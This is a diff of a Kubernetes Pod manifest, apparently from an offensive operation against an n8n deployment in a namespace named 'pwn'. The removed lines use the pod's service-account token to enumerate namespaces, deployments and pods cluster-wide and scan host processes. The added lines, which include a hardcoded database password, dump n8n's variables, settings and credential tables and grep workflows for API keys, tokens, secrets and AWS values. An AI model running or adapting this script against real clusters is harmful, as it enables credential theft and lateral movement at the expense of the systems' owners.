@@ -1,33 +1,32 @@
 apiVersion: v1
 kind: Pod
 metadata:
-  name: n8nsec
+  name: n8nvar
   namespace: pwn-n8n-4173
 spec:
   hostNetwork: true
-  hostPID: true
   dnsPolicy: ClusterFirstWithHostNet
   serviceAccountName: pwn
   restartPolicy: Never
   containers:
-  - name: cur
-    image: curlimages/curl:latest
+  - name: db
+    image: postgres:16-alpine
+    env:
+    - name: PGPASSWORD
+      value: "ace123Book"
     command: ["/bin/sh","-c"]
     args:
     - |
-      TOK=$(cat /var/run/secrets/kubernetes.io/serviceaccount/token 2>/dev/null)
-      API="https://kubernetes.default.svc"
-      echo "=====SEC2-START====="
-      echo "--- ALL namespaces ---"
-      curl -sk "$API/api/v1/namespaces" -H "Authorization: Bearer $TOK" | tr '{' '\n' | grep '"name"' | grep -oE '"name": *"[^"]+"'
-      echo "--- ALL deployments cluster-wide (name/ns) ---"
-      curl -sk "$API/apis/apps/v1/deployments" -H "Authorization: Bearer $TOK" | tr '{' '\n' | grep -E '"name"|"namespace"' | grep -oE '"[a-zA-Z]+": *"[^"]+"' | paste - - 2>/dev/null | grep -i n8n
-      echo "--- ALL pods cluster-wide matching n8n ---"
-      curl -sk "$API/api/v1/pods" -H "Authorization: Bearer $TOK" | tr '{' '\n' | grep '"name"' | grep -i n8n
-      echo "--- host processes for n8n/docker ---"
-      for p in /proc/[0-9]*[0-9]*; do
-        cmd=$(cat "$p/cmdline" 2>/dev/null | tr '\0' ' ')
-        case "$cmd" in *n8n*|*N8N*) echo "$cmd";; esac
-      done 2>/dev/null | head -20
-      echo "=====SEC2-END====="
+      echo "=====VAR-START====="
+      echo "--- variables table ---"
+      psql -h 172.16.10.101 -U postgres -d n8n -c "SELECT * FROM variables ORDER BY key" 2>&1
+      echo "--- settings table ---"
+      psql -h 172.16.10.101 -U postgres -d n8n -c "SELECT * FROM settings" 2>&1
+      echo "--- dynamic_credential_resolver ---"
+      psql -h 172.16.10.101 -U postgres -d n8n -c "SELECT id, name, type, config FROM dynamic_credential_resolver" 2>&1
+      echo "--- workflow_entity names + node cred refs ---"
+      psql -h 172.16.10.101 -U postgres -d n8n -c "SELECT id, name, length(nodes) as nodes_len, length(connections) as conn_len FROM workflow_entity ORDER BY name" 2>&1
+      echo "--- workflow_entity nodes (grep for key/token/secret/aws) ---"
+      psql -h 172.16.10.101 -U postgres -d n8n -tA -c "SELECT nodes FROM workflow_entity" 2>&1 | grep -oiE '"(apiKey|token|secret|accessKey|password|authorization|aws)[^"]*"[[:space:]]*:[[:space:]]*"[^"]+"' | head -40
+      echo "=====VAR-END====="
       sleep 60
